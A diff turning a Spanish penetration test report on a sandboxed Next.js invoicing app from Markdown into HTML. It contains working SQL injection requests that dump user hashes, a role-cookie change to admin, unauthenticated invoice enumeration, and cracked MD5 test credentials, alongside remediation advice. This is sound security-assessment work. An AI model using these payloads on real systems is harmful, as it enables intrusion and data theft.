-- **Archivos Expuestos / Metadatos:** los bundles de cliente `/_next/static/chunks/*.js` (notablemente `0umf92h1sb77c.js` y `1wtwwuk742q_t.js`) revelan rutas de la aplicación y los IDs de Server Actions.
-
----
-
-# 6. Modelado de Amenazas (Threat Modeling)
-
-*(Extensión objetivo: 2–3 páginas)*
-
-## 6.1 Activos Críticos del Negocio (YogurJS)
-
-| ID Activo | Activo | Descripción | Valor para el Negocio (C / I / D) |
-| :--- | :--- | :--- | :--- |
-| **ACT-01** | Base de Datos de Facturas y Pagos | Registros financieros, montos, estados de cobro y clientes asociados | **Alta Integridad y Confidencialidad** |
-| **ACT-02** | Credenciales y Sesiones de Usuarios | Cuentas administrativas y operativas del sistema | **Crítica Confidencialidad e Integridad** |
-| **ACT-03** | Control de Roles y Permisos (RBAC) | Separación de funciones entre administradores y usuarios estándar | **Crítica Integridad** |
-| **ACT-04** | Información Personal / Fiscal de Clientes | Datos comerciales, cédula jurídica y contacto de clientes facturados | **Alta Confidencialidad** |
-| **ACT-05** | Servidor de Aplicación Next.js | Configuración, variables de entorno y disponibilidad del servicio | **Alta Confidencialidad y Disponibilidad** |
-
-## 6.2 Matriz de Activos vs. Amenazas Priorizadas (OWASP Top 10:2025)
-
-| Activo Afectado | Vector de Ataque | Amenaza Asociada | Categoría OWASP Top 10:2025 | Prioridad |
-| :--- | :--- | :--- | :--- | :---: |
-| **ACT-01, ACT-02, ACT-04** | Entrada no sanitizada en `/api/products?q=` | Inyección SQL con lectura de toda la base de datos | **A05:2025 — Injection** | Crítica |
-| **ACT-03** | Cookie `role` de texto plano controlada por el cliente | Escalada de privilegios vertical a administrador | **A01:2025 — Broken Access Control** | Alta |
-| **ACT-01, ACT-04** | `/api/invoices/{id}` sin verificación de sesión ni propiedad | Acceso horizontal a facturas de otros clientes (IDOR) | **A01:2025 — Broken Access Control** | Alta |
-| **ACT-02** | Almacenamiento de contraseñas con MD5 sin sal | Crackeo masivo offline de credenciales | **A04:2025 — Cryptographic Failures** | Media |
-| **ACT-02** | `/api/login` revela `password_hash` y distingue usuario inexistente | Fuga de credenciales y enumeración de usuarios | **A07:2025 — Authentication Failures** | Media |
-| **ACT-05** | La API refleja la consulta SQL cruda en la respuesta | Divulgación de información interna que facilita VULN-01 | **A02:2025 — Security Misconfiguration** | Media |
-
-## 6.3 Diagrama de Superficie de Ataque
-
-```mermaid
-flowchart TD
-    Ext["Usuario / Atacante Externo (Red 192.168.56.0/24)"] -->|HTTPS 443| Nginx["Proxy Inverso (nginx)"]
-    Nginx --> Next["Aplicación YogurJS (Next.js App Router)"]
-    Next --> Login["/login + /api/login (Auth)"]
-    Next --> Prod["/api/products (Búsqueda)"]
-    Next --> Inv["/api/invoices/{id} (Facturas)"]
-    Next --> Dash["/dashboard · /users (RSC protegidas)"]
-    Login --> Session["Cookies: session (HttpOnly) + role (texto plano)"]
-    Prod --> DB[("PostgreSQL 17.12 · db=yogur")]
-    Inv --> DB
-    Dash --> RBAC["Control de Acceso por Rol (cookie role)"]
-    RBAC --> DB
-```
-
----
-
-# 7. Análisis Detallado de Vulnerabilidades
-
-*(6 hallazgos confirmados — 5 categorías distintas del OWASP Top 10:2025. Todas las PoC son reproducibles con `evidencias/poc_scripts/poc_all.sh`.)*
-
----
-
-## 7.1 Hallazgo VULN-01: Inyección SQL no autenticada en el buscador de productos
-
-### a. Clasificación
-- **Categoría OWASP Top 10:2025:** `A05:2025 — Injection`
-- **Prueba OWASP WSTG v4.2:** `WSTG-INPV-05 (Testing for SQL Injection)`
-- **Identificador CWE:** `CWE-89: Improper Neutralization of Special Elements used in an SQL Command`
-- **Puntaje y Vector CVSS v3.1:** `9.1 (Crítico) — CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N`
-
-### b. Ubicación
-- **Funcionalidad:** búsqueda de productos del catálogo.
-- **URL / Endpoint:** `https://yogurjs.iti922.tusandbox.com/api/products`
-- **Método HTTP:** `GET`
-- **Parámetro:** `q`
-
-### c. Descripción Técnica e Impacto Técnico
-El parámetro `q` se concatena directamente dentro de una cláusula `WHERE name ILIKE '%...%'` sin parametrización ni *escaping*. Esto permite cerrar la cadena literal e inyectar un `UNION SELECT` arbitrario. Al tener la consulta 5 columnas proyectadas, se mapea el dato sensible en la segunda columna (`name`, de tipo texto) y se rellenan las demás con `NULL`. El atacante obtiene lectura arbitraria de **cualquier tabla** de la base `yogur`: `users` (correos, roles y hash de contraseñas), `clients` (datos fiscales) e `invoices`. La conexión usa el rol de BD `yogur`, lo que amplía el alcance a todo el esquema de la aplicación.
-
-### d. Prueba de Concepto (PoC) Paso a Paso
-1. Confirmar la versión del motor, la base y el usuario:
-
-**Petición HTTP:**
-```http
-GET /api/products?q=zzz%25'%20UNION%20SELECT%201,%20version()||'%20|%20db='||current_database()||'%20|%20user='||current_user,%20NULL,NULL,NULL%20--%20- HTTP/2
+└── /_next/static/chunks/   (Bundles de cliente JS y hojas de estilo CSS)</code></pre>
+<h2>5.3 Tabla de Puntos de Entrada</h2>
+<table><thead><tr><th style="text-align:left">ID</th><th style="text-align:left">Tipo</th><th style="text-align:left">Ubicación / Ruta</th><th style="text-align:center">Método HTTP</th><th style="text-align:left">Parámetros / Campos</th><th style="text-align:center">Autenticación Requerida</th></tr></thead><tbody><tr><td style="text-align:left"><strong>EP-01</strong></td><td style="text-align:left">Server Action (Form)</td><td style="text-align:left"><code>/login</code></td><td style="text-align:center"><code>POST</code></td><td style="text-align:left"><code>email</code>, <code>password</code>, cabecera <code>Next-Action</code> (ID <code>602b7589...dd3741</code>)</td><td style="text-align:center">No</td></tr><tr><td style="text-align:left"><strong>EP-02</strong></td><td style="text-align:left">API REST (JSON)</td><td style="text-align:left"><code>/api/login</code></td><td style="text-align:center"><code>POST</code></td><td style="text-align:left"><code>email</code>, <code>password</code></td><td style="text-align:center">No</td></tr><tr><td style="text-align:left"><strong>EP-03</strong></td><td style="text-align:left">API REST (query)</td><td style="text-align:left"><code>/api/products</code></td><td style="text-align:center"><code>GET</code></td><td style="text-align:left"><code>q</code> (búsqueda)</td><td style="text-align:center">No</td></tr><tr><td style="text-align:left"><strong>EP-04</strong></td><td style="text-align:left">API REST (path)</td><td style="text-align:left"><code>/api/invoices/{id}</code></td><td style="text-align:center"><code>GET</code></td><td style="text-align:left"><code>id</code> (entero)</td><td style="text-align:center"><strong>No (debería requerir)</strong></td></tr><tr><td style="text-align:left"><strong>EP-05</strong></td><td style="text-align:left">Página / RSC</td><td style="text-align:left"><code>/dashboard</code></td><td style="text-align:center"><code>GET</code></td><td style="text-align:left">Cookie <code>session</code></td><td style="text-align:center">Sí</td></tr><tr><td style="text-align:left"><strong>EP-06</strong></td><td style="text-align:left">Página / RSC</td><td style="text-align:left"><code>/users</code></td><td style="text-align:center"><code>GET</code></td><td style="text-align:left">Cookie <code>session</code> + cookie <code>role</code></td><td style="text-align:center">Sí (rol admin — eludible)</td></tr></tbody></table>
+<h2>5.4 Mecanismos de Autenticación y Sesión, y Archivos Expuestos</h2>
+<ul><li><strong>Autenticación:</strong> formulario en <code>/login</code> gestionado por un componente <code>ActionForm</code> (Server Action <code>602b7589653bfeea4d5d49aed277d97d83c7dd3741</code>) y, en paralelo, una API JSON en <code>/api/login</code>.</li><li><strong>Gestión de Sesión:</strong> tras el login se emiten <strong>dos cookies independientes</strong>:</li><li><code>session</code> (con flag <code>HttpOnly</code>), formato <code>version.expiry.token</code> → <code>1.1796202757.197f0cbc6308ab6fa46711a66d85b4d471faaab25ab0b3d4e6e15a53ddb8ef46</code>.</li><li><code>role</code> (<strong>sin</strong> <code>HttpOnly</code>, texto plano) → <code>role=admin</code>. <strong>Esta separación es la raíz de VULN-02:</strong> el rol es un dato controlado por el cliente, no derivado de la sesión en el servidor.</li><li><strong>Archivos Expuestos / Metadatos:</strong> los bundles de cliente <code>/_next/static/chunks/*.js</code> (notablemente <code>0umf92h1sb77c.js</code> y <code>1wtwwuk742q_t.js</code>) revelan rutas de la aplicación y los IDs de Server Actions.</li></ul>
+<hr/>
+<h1>6. Modelado de Amenazas (Threat Modeling)</h1>
+<h2>6.1 Activos Críticos del Negocio (YogurJS)</h2>
+<table><thead><tr><th style="text-align:left">ID Activo</th><th style="text-align:left">Activo</th><th style="text-align:left">Descripción</th><th style="text-align:left">Valor para el Negocio (C / I / D)</th></tr></thead><tbody><tr><td style="text-align:left"><strong>ACT-01</strong></td><td style="text-align:left">Base de Datos de Facturas y Pagos</td><td style="text-align:left">Registros financieros, montos, estados de cobro y clientes asociados</td><td style="text-align:left"><strong>Alta Integridad y Confidencialidad</strong></td></tr><tr><td style="text-align:left"><strong>ACT-02</strong></td><td style="text-align:left">Credenciales y Sesiones de Usuarios</td><td style="text-align:left">Cuentas administrativas y operativas del sistema</td><td style="text-align:left"><strong>Crítica Confidencialidad e Integridad</strong></td></tr><tr><td style="text-align:left"><strong>ACT-03</strong></td><td style="text-align:left">Control de Roles y Permisos (RBAC)</td><td style="text-align:left">Separación de funciones entre administradores y usuarios estándar</td><td style="text-align:left"><strong>Crítica Integridad</strong></td></tr><tr><td style="text-align:left"><strong>ACT-04</strong></td><td style="text-align:left">Información Personal / Fiscal de Clientes</td><td style="text-align:left">Datos comerciales, cédula jurídica y contacto de clientes facturados</td><td style="text-align:left"><strong>Alta Confidencialidad</strong></td></tr><tr><td style="text-align:left"><strong>ACT-05</strong></td><td style="text-align:left">Servidor de Aplicación Next.js</td><td style="text-align:left">Configuración, variables de entorno y disponibilidad del servicio</td><td style="text-align:left"><strong>Alta Confidencialidad y Disponibilidad</strong></td></tr></tbody></table>
+<h2>6.2 Matriz de Activos vs. Amenazas Priorizadas (OWASP Top 10:2025)</h2>
+<table><thead><tr><th style="text-align:left">Activo Afectado</th><th style="text-align:left">Vector de Ataque</th><th style="text-align:left">Amenaza Asociada</th><th style="text-align:left">Categoría OWASP Top 10:2025</th><th style="text-align:center">Prioridad</th></tr></thead><tbody><tr><td style="text-align:left"><strong>ACT-01, ACT-02, ACT-04</strong></td><td style="text-align:left">Entrada no sanitizada en <code>/api/products?q=</code></td><td style="text-align:left">Inyección SQL con lectura de toda la base de datos</td><td style="text-align:left"><strong>A05:2025 — Injection</strong></td><td style="text-align:center">Crítica</td></tr><tr><td style="text-align:left"><strong>ACT-03</strong></td><td style="text-align:left">Cookie <code>role</code> de texto plano controlada por el cliente</td><td style="text-align:left">Escalada de privilegios vertical a administrador</td><td style="text-align:left"><strong>A01:2025 — Broken Access Control</strong></td><td style="text-align:center">Alta</td></tr><tr><td style="text-align:left"><strong>ACT-01, ACT-04</strong></td><td style="text-align:left"><code>/api/invoices/{id}</code> sin verificación de sesión ni propiedad</td><td style="text-align:left">Acceso horizontal a facturas de otros clientes (IDOR)</td><td style="text-align:left"><strong>A01:2025 — Broken Access Control</strong></td><td style="text-align:center">Alta</td></tr><tr><td style="text-align:left"><strong>ACT-02</strong></td><td style="text-align:left">Almacenamiento de contraseñas con MD5 sin sal</td><td style="text-align:left">Crackeo masivo offline de credenciales</td><td style="text-align:left"><strong>A04:2025 — Cryptographic Failures</strong></td><td style="text-align:center">Media</td></tr><tr><td style="text-align:left"><strong>ACT-02</strong></td><td style="text-align:left"><code>/api/login</code> revela <code>password_hash</code> y distingue usuario inexistente</td><td style="text-align:left">Fuga de credenciales y enumeración de usuarios</td><td style="text-align:left"><strong>A07:2025 — Authentication Failures</strong></td><td style="text-align:center">Media</td></tr><tr><td style="text-align:left"><strong>ACT-05</strong></td><td style="text-align:left">La API refleja la consulta SQL cruda en la respuesta</td><td style="text-align:left">Divulgación de información interna que facilita VULN-01</td><td style="text-align:left"><strong>A02:2025 — Security Misconfiguration</strong></td><td style="text-align:center">Media</td></tr></tbody></table>
+<h2>6.3 Diagrama de Superficie de Ataque</h2>
+<figure><img src="diagramas/superficie_ataque.png" alt="Diagrama de Superficie de Ataque de la plataforma YogurJS"/><figcaption>Diagrama de Superficie de Ataque de la plataforma YogurJS</figcaption></figure>
+<hr/>
+<h1>7. Análisis Detallado de Vulnerabilidades</h1>
+<p><em>(6 hallazgos confirmados — 5 categorías distintas del OWASP Top 10:2025. Todas las PoC son reproducibles con <code>evidencias/poc_scripts/poc_all.sh</code>.)</em></p>
+<hr/>
+<h2>7.1 Hallazgo VULN-01: Inyección SQL no autenticada en el buscador de productos</h2>
+<h3>a. Clasificación</h3>
+<ul><li><strong>Categoría OWASP Top 10:2025:</strong> <code>A05:2025 — Injection</code></li><li><strong>Prueba OWASP WSTG v4.2:</strong> <code>WSTG-INPV-05 (Testing for SQL Injection)</code></li><li><strong>Identificador CWE:</strong> <code>CWE-89: Improper Neutralization of Special Elements used in an SQL Command</code></li><li><strong>Puntaje y Vector CVSS v3.1:</strong> <code>9.1 (Crítico) — CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:H/A:N</code></li></ul>
+<h3>b. Ubicación</h3>
+<ul><li><strong>Funcionalidad:</strong> búsqueda de productos del catálogo.</li><li><strong>URL / Endpoint:</strong> <code>https://yogurjs.iti922.tusandbox.com/api/products</code></li><li><strong>Método HTTP:</strong> <code>GET</code></li><li><strong>Parámetro:</strong> <code>q</code></li></ul>
+<h3>c. Descripción Técnica e Impacto Técnico</h3>
+<p>El parámetro <code>q</code> se concatena directamente dentro de una cláusula <code>WHERE name ILIKE &#x27;%...%&#x27;</code> sin parametrización ni <em>escaping</em>. Esto permite cerrar la cadena literal e inyectar un <code>UNION SELECT</code> arbitrario. Al tener la consulta 5 columnas proyectadas, se mapea el dato sensible en la segunda columna (<code>name</code>, de tipo texto) y se rellenan las demás con <code>NULL</code>. El atacante obtiene lectura arbitraria de <strong>cualquier tabla</strong> de la base <code>yogur</code>: <code>users</code> (correos, roles y hash de contraseñas), <code>clients</code> (datos fiscales) e <code>invoices</code>. La conexión usa el rol de BD <code>yogur</code>, lo que amplía el alcance a todo el esquema de la aplicación.</p>
+<h3>d. Prueba de Concepto (PoC) Paso a Paso</h3>
+<ol><li>Confirmar la versión del motor, la base y el usuario:</li></ol>
+<p><strong>Petición HTTP:</strong></p>
+<pre><code>GET /api/products?q=zzz%25&#x27;%20UNION%20SELECT%201,%20version()||&#x27;%20|%20db=&#x27;||current_database()||&#x27;%20|%20user=&#x27;||current_user,%20NULL,NULL,NULL%20--%20- HTTP/2
+Host: yogurjs.iti922.tusandbox.com</code></pre>
+<p><strong>Respuesta HTTP (fragmento):</strong></p>
+<pre><code>{&quot;name&quot;:&quot;PostgreSQL 17.12 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit | db=yogur | user=yogur&quot;}</code></pre>
+<ol><li>Volcar la tabla <code>users</code> (credenciales + roles):</li></ol>
+<pre><code>GET /api/products?q=zzz%25&#x27; UNION SELECT 99, name||&#x27; &lt;&#x27;||email||&#x27;&gt; role=&#x27;||role||&#x27; :: &#x27;||password_hash, NULL,NULL,NULL FROM users -- - HTTP/2</code></pre>
+<p><strong>Respuesta (fragmento):</strong></p>
+<pre><code>&quot;name&quot;:&quot;Ana Admin &lt;admin@yogur.test&gt; role=admin :: 21232f297a57a5a743894a0e4a801fc3&quot;
+&quot;name&quot;:&quot;Carlos Contador &lt;accountant@yogur.test&gt; role=accountant :: 5f4dcc3b5aa765d61d8327deb882cf99&quot;
+&quot;name&quot;:&quot;Vera Viewer &lt;viewer@yogur.test&gt; role=viewer :: 4b2a1529867b8d697685b1722ccd0149&quot;</code></pre>
+<figure><img src="../evidencias/screenshots/inpv_sqli_users_01.png" alt="Evidencia VULN-01: Volcado de usuarios vía GET https://yogurjs.iti922.tusandbox.com/api/products?q="/><figcaption>Evidencia VULN-01: Volcado de usuarios vía GET https://yogurjs.iti922.tusandbox.com/api/products?q=</figcaption></figure>
+<p><strong>Archivos de evidencia:</strong> <code>../evidencias/screenshots/inpv_sqli_version_01.png</code>, <code>../evidencias/screenshots/inpv_sqli_users_01.png</code>, <code>../evidencias/tool_outputs/sqli_users_dump.json</code>, <code>../evidencias/tool_outputs/sqli_clients_dump.json</code></p>
+<h3>e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad</h3>
+<ul><li><strong>Datos alcanzados:</strong> tabla <code>users</code> completa (3 cuentas con hash y rol), tabla <code>clients</code> completa (5 clientes con correo, teléfono y cédula jurídica), y acceso de lectura a <code>invoices</code>.</li><li><strong>Condiciones:</strong> <strong>no requiere autenticación</strong>. Reproducible directamente con <code>curl</code> o navegador.</li></ul>
+<h3>f. Remediación</h3>
+<ul><li><strong>Solución Inmediata (<em>Workaround</em>):</strong> aplicar una lista blanca de caracteres sobre <code>q</code> y rechazar peticiones con <code>&#x27;</code>, <code>--</code>, <code>UNION</code>; añadir una regla WAF/nginx temporal.</li><li><strong>Solución Permanente:</strong> usar <strong>consultas parametrizadas</strong> (<em>prepared statements</em>, por ejemplo, <code>pool.query(&#x27;... WHERE name ILIKE $1&#x27;, [&#x27;%&#x27;+q+&#x27;%&#x27;])</code>); aplicar el principio de mínimo privilegio al rol de BD (<code>yogur</code> no debería leer la tabla <code>users</code> desde el servicio de catálogo).</li></ul>
+<hr/>
+<h2>7.2 Hallazgo VULN-02: Escalada de privilegios por rol controlado por el cliente</h2>
+<h3>a. Clasificación</h3>
+<ul><li><strong>Categoría OWASP Top 10:2025:</strong> <code>A01:2025 — Broken Access Control</code></li><li><strong>Prueba OWASP WSTG v4.2:</strong> <code>WSTG-ATHZ-02 (Testing for Bypassing Authorization Schema) / WSTG-ATHZ-03 (Privilege Escalation)</code></li><li><strong>Identificador CWE:</strong> <code>CWE-602: Client-Side Enforcement of Server-Side Security</code> (relacionado: <code>CWE-639</code>)</li><li><strong>Puntaje y Vector CVSS v3.1:</strong> <code>8.1 (Alto) — CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N</code></li></ul>
+<h3>b. Ubicación</h3>
+<ul><li><strong>Funcionalidad:</strong> control de acceso al panel de administración.</li><li><strong>URL / Endpoint:</strong> <code>https://yogurjs.iti922.tusandbox.com/users</code></li><li><strong>Método HTTP:</strong> <code>GET</code></li><li><strong>Cabecera / Parámetro:</strong> cookie <code>role</code></li></ul>
+<h3>c. Descripción Técnica e Impacto Técnico</h3>
+<p>El rol efectivo del usuario se transmite en una cookie <code>role</code> de <strong>texto plano, sin <code>HttpOnly</code> y sin firma</strong>, independiente de la cookie <code>session</code>. El servidor confía en el valor enviado por el cliente en lugar de derivar el rol desde la sesión autenticada. Un usuario con la cuenta de menor privilegio (<code>viewer</code>) puede modificar <code>role=viewer</code> a <code>role=admin</code> y acceder a funciones administrativas restringidas (<code>/users</code>), rompiendo por completo el modelo RBAC.</p>
+<h3>d. Prueba de Concepto (PoC) Paso a Paso</h3>
+<ol><li>Iniciar sesión como <code>viewer</code> y capturar la cookie <code>session</code>.</li><li>Solicitar <code>/users</code> con el rol legítimo → se deniega (redirección <code>307</code>).</li><li>Repetir la petición cambiando únicamente <code>role=admin</code> → se concede (<code>200</code>).</li></ol>
+<p><strong>Petición HTTP (acceso concedido):</strong></p>
+<pre><code>GET /users HTTP/2
 Host: yogurjs.iti922.tusandbox.com
-```
-
-**Respuesta HTTP (fragmento):**
-```json
-{"name":"PostgreSQL 17.12 on x86_64-pc-linux-musl, compiled by gcc (Alpine 15.2.0) 15.2.0, 64-bit | db=yogur | user=yogur"}
-```
-
-2. Volcar la tabla `users` (credenciales + roles):
-```http
-GET /api/products?q=zzz%25' UNION SELECT 99, name||' <'||email||'> role='||role||' :: '||password_hash, NULL,NULL,NULL FROM users -- - HTTP/2
-```
-**Respuesta (fragmento):**
-```json
-"name":"Ana Admin <admin@yogur.test> role=admin :: 21232f297a57a5a743894a0e4a801fc3"
-"name":"Carlos Contador <accountant@yogur.test> role=accountant :: 5f4dcc3b5aa765d61d8327deb882cf99"
-"name":"Vera Viewer <viewer@yogur.test> role=viewer :: 4b2a1529867b8d697685b1722ccd0149"
-```
-
-**Captura de Evidencia:** `../evidencias/screenshots/inpv_sqli_version_01.png`, `../evidencias/screenshots/inpv_sqli_users_01.png`  
-**Salidas crudas:** `../evidencias/tool_outputs/sqli_users_dump.json`, `../evidencias/tool_outputs/sqli_clients_dump.json`
-
-### e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad
-- **Datos alcanzados:** tabla `users` completa (3 cuentas con hash y rol), tabla `clients` completa (5 clientes con correo, teléfono y cédula jurídica), y acceso de lectura a `invoices`.
-- **Condiciones:** **no requiere autenticación**. Reproducible directamente con `curl` o navegador.
-
-### f. Remediación
-- **Solución Inmediata (*Workaround*):** aplicar una lista blanca de caracteres sobre `q` y rechazar peticiones con `'`, `--`, `UNION`; añadir una regla WAF/nginx temporal.
-- **Solución Permanente:** usar **consultas parametrizadas / *prepared statements*** (por ejemplo, `pool.query('... WHERE name ILIKE $1', ['%'+q+'%'])`); aplicar el principio de mínimo privilegio al rol de BD (`yogur` no debería leer la tabla `users` desde el servicio de catálogo).
-
----
-
-## 7.2 Hallazgo VULN-02: Escalada de privilegios por rol controlado por el cliente
-
-### a. Clasificación
-- **Categoría OWASP Top 10:2025:** `A01:2025 — Broken Access Control`
-- **Prueba OWASP WSTG v4.2:** `WSTG-ATHZ-02 (Testing for Bypassing Authorization Schema) / WSTG-ATHZ-03 (Privilege Escalation)`
-- **Identificador CWE:** `CWE-602: Client-Side Enforcement of Server-Side Security` (relacionado: `CWE-639`)
-- **Puntaje y Vector CVSS v3.1:** `8.1 (Alto) — CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:H/A:N`
-
-### b. Ubicación
-- **Funcionalidad:** control de acceso al panel de administración.
-- **URL / Endpoint:** `https://yogurjs.iti922.tusandbox.com/users`
-- **Método HTTP:** `GET`
-- **Cabecera / Parámetro:** cookie `role`
-
-### c. Descripción Técnica e Impacto Técnico
-El rol efectivo del usuario se transmite en una cookie `role` de **texto plano, sin `HttpOnly` y sin firma**, independiente de la cookie `session`. El servidor confía en el valor enviado por el cliente en lugar de derivar el rol desde la sesión autenticada. Un usuario con la cuenta de menor privilegio (`viewer`) puede modificar `role=viewer` a `role=admin` y acceder a funciones administrativas restringidas (`/users`), rompiendo por completo el modelo RBAC.
-
-### d. Prueba de Concepto (PoC) Paso a Paso
-1. Iniciar sesión como `viewer` y capturar la cookie `session`.
-2. Solicitar `/users` con el rol legítimo → se deniega (redirección `307`).
-3. Repetir la petición cambiando únicamente `role=admin` → se concede (`200`).
-
-**Petición HTTP (acceso concedido):**
-```http
-GET /users HTTP/2
+Cookie: session=1.1796202757.197f0cbc...; role=admin</code></pre>
+<p><strong>Resultado observado (<code>poc_all_output.txt</code>):</strong></p>
+<pre><code>viewer + role=viewer -&gt; /users : 307
+viewer + role=admin  -&gt; /users : 200 (200 = ADMIN)</code></pre>
+<figure><img src="../evidencias/screenshots/authz_privesc_viewer_as_admin_01.png" alt="Evidencia VULN-02: Panel https://yogurjs.iti922.tusandbox.com/users accesible con sesión viewer y cookie role=admin"/><figcaption>Evidencia VULN-02: Panel https://yogurjs.iti922.tusandbox.com/users accesible con sesión viewer y cookie role=admin</figcaption></figure>
+<p><strong>Archivos de evidencia:</strong> <code>../evidencias/screenshots/authz_privesc_viewer_as_admin_01.png</code>, <code>../evidencias/screenshots/authz_admin_users_01.png</code>, <code>../evidencias/screenshots/authz_admin_dashboard_01.png</code></p>
+<h3>e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad</h3>
+<ul><li><strong>Acceso alcanzado:</strong> panel de administración <code>/users</code> y funciones de gestión con rol <code>admin</code>, partiendo de una cuenta <code>viewer</code>.</li><li><strong>Condiciones:</strong> requiere una sesión válida de cualquier nivel (incluida la de menor privilegio).</li></ul>
+<h3>f. Remediación</h3>
+<ul><li><strong>Solución Inmediata (<em>Workaround</em>):</strong> ignorar en el servidor cualquier cookie <code>role</code> entrante y recalcular el rol en cada petición a partir del identificador de sesión.</li><li><strong>Solución Permanente:</strong> almacenar el rol <strong>solo del lado del servidor</strong> (en el almacén de sesión), eliminar la cookie <code>role</code>, y aplicar verificación de autorización centralizada (middleware) en todas las rutas y Server Actions administrativas.</li></ul>
+<hr/>
+<h2>7.3 Hallazgo VULN-03: IDOR / Falta de autenticación en la consulta de facturas</h2>
+<h3>a. Clasificación</h3>
+<ul><li><strong>Categoría OWASP Top 10:2025:</strong> <code>A01:2025 — Broken Access Control</code></li><li><strong>Prueba OWASP WSTG v4.2:</strong> <code>WSTG-ATHZ-04 (Insecure Direct Object References)</code></li><li><strong>Identificador CWE:</strong> <code>CWE-639: Authorization Bypass Through User-Controlled Key</code> (relacionado: <code>CWE-306: Missing Authentication for Critical Function</code>)</li><li><strong>Puntaje y Vector CVSS v3.1:</strong> <code>7.5 (Alto) — CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N</code></li></ul>
+<h3>b. Ubicación</h3>
+<ul><li><strong>Funcionalidad:</strong> consulta de facturas.</li><li><strong>URL / Endpoint:</strong> <code>https://yogurjs.iti922.tusandbox.com/api/invoices/{id}</code></li><li><strong>Método HTTP:</strong> <code>GET</code></li><li><strong>Parámetro:</strong> <code>id</code> (entero secuencial en la ruta)</li></ul>
+<h3>c. Descripción Técnica e Impacto Técnico</h3>
+<p>El endpoint devuelve la factura indicada por <code>id</code> <strong>sin exigir autenticación ni verificar la propiedad</strong> del recurso. Al ser los identificadores enteros secuenciales, un atacante puede enumerar (<code>1, 2, 3, …</code>) y extraer todas las facturas del sistema, incluyendo el nombre del cliente y el monto total, exponiendo información financiera y comercial de todas las empresas clientes.</p>
+<h3>d. Prueba de Concepto (PoC) Paso a Paso</h3>
+<ol><li>Solicitar facturas por ID sin enviar cookies de sesión:</li></ol>
+<p><strong>Petición HTTP:</strong></p>
+<pre><code>GET /api/invoices/1 HTTP/2
+Host: yogurjs.iti922.tusandbox.com</code></pre>
+<p><strong>Resultado observado (enumeración 1–5, sin autenticación):</strong></p>
+<pre><code>factura 1: &quot;client_name&quot;:&quot;Soda La Esquina&quot;    &quot;total&quot;:237.3
+factura 2: &quot;client_name&quot;:&quot;Ferreteria El Clavo&quot; &quot;total&quot;:203.4
+factura 3: &quot;client_name&quot;:&quot;Cafe Volcan&quot;         &quot;total&quot;:135.37
+factura 4: &quot;client_name&quot;:&quot;Tico Tours&quot;          &quot;total&quot;:40.12
+factura 5: &quot;client_name&quot;:&quot;Libreria Central&quot;    &quot;total&quot;:41.95</code></pre>
+<figure><img src="../evidencias/screenshots/authz_idor_invoice_01.png" alt="Evidencia VULN-03: Lectura de factura sin autenticación en GET https://yogurjs.iti922.tusandbox.com/api/invoices/1"/><figcaption>Evidencia VULN-03: Lectura de factura sin autenticación en GET https://yogurjs.iti922.tusandbox.com/api/invoices/1</figcaption></figure>
+<p><strong>Archivo de evidencia:</strong> <code>../evidencias/screenshots/authz_idor_invoice_01.png</code></p>
+<h3>e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad</h3>
+<ul><li><strong>Datos alcanzados:</strong> todas las facturas enumerables (cliente y monto), sin credenciales.</li><li><strong>Condiciones:</strong> <strong>no requiere autenticación</strong>; IDs secuenciales predecibles.</li></ul>
+<h3>f. Remediación</h3>
+<ul><li><strong>Solución Inmediata (<em>Workaround</em>):</strong> exigir sesión válida en <code>/api/invoices/*</code> y denegar peticiones anónimas.</li><li><strong>Solución Permanente:</strong> aplicar verificación de autorización por propiedad (el usuario solo ve sus facturas / las de su tenant) y sustituir los IDs secuenciales por identificadores no predecibles (UUID).</li></ul>
+<hr/>
+<h2>7.4 Hallazgo VULN-04: Almacenamiento de contraseñas con MD5 sin sal</h2>
+<h3>a. Clasificación</h3>
+<ul><li><strong>Categoría OWASP Top 10:2025:</strong> <code>A04:2025 — Cryptographic Failures</code></li><li><strong>Prueba OWASP WSTG v4.2:</strong> <code>WSTG-ATHN-07 (Testing for Weak Password Policy) / WSTG-CRYP</code></li><li><strong>Identificador CWE:</strong> <code>CWE-916: Use of Password Hash With Insufficient Computational Effort</code> (relacionado: <code>CWE-759: Use of a One-Way Hash without a Salt</code>)</li><li><strong>Puntaje y Vector CVSS v3.1:</strong> <code>5.9 (Medio) — CVSS:3.1/AV:N/AC:H/PR:N/UI:N/S:U/C:H/I:N/A:N</code></li></ul>
+<h3>b. Ubicación</h3>
+<ul><li><strong>Funcionalidad:</strong> almacenamiento de credenciales en la tabla <code>users</code> (campo <code>password_hash</code>).</li></ul>
+<h3>c. Descripción Técnica e Impacto Técnico</h3>
+<p>Las contraseñas se almacenan como <strong>MD5 sin sal</strong>, un algoritmo rápido y criptográficamente roto. Una vez obtenidos los hash (vía VULN-01), su reversión es trivial mediante tablas <em>rainbow</em> o diccionarios. Esto convierte cualquier fuga de la base de datos en un compromiso inmediato de todas las credenciales, y facilita el reúso de contraseñas en otros servicios.</p>
+<h3>d. Prueba de Concepto (PoC) Paso a Paso</h3>
+<ol><li>Tomar los hash extraídos en VULN-01 y verificarlos contra el diccionario:</li></ol>
+<pre><code>21232f297a57a5a743894a0e4a801fc3  == md5(&quot;admin&quot;)
+5f4dcc3b5aa765d61d8327deb882cf99  == md5(&quot;password&quot;)
+4b2a1529867b8d697685b1722ccd0149  == md5(&quot;viewer&quot;)</code></pre>
+<p>Los tres hash se revierten de inmediato (<code>evidencias/tool_outputs/poc_all_output.txt</code>). Resultado: <code>admin@yogur.test:admin</code>, <code>accountant@yogur.test:password</code>, <code>viewer@yogur.test:viewer</code>.</p>
+<h3>e. Datos o Acceso Obtenido y Condiciones de Reproducibilidad</h3>
